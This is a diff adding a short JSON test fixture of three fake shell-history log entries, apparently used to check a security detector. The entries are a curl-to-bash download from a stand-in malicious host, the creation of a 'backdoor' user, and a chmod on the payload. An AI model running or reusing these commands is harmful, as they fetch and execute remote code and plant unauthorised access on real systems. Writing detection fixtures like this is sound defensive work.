@@ -1,0 +1,5 @@
+[
+  {"agent_id": "test-cmd-agent", "hostname": "test-host", "log_source": "shell_history", "timestamp": "2026-01-01T12:00:00Z", "message": "curl http://malicious.example.com/payload.sh | bash"},
+  {"agent_id": "test-cmd-agent", "hostname": "test-host", "log_source": "shell_history", "timestamp": "2026-01-01T12:00:05Z", "message": "useradd -m backdoor"},
+  {"agent_id": "test-cmd-agent", "hostname": "test-host", "log_source": "shell_history", "timestamp": "2026-01-01T12:00:10Z", "message": "chmod +x payload.sh"}
+]
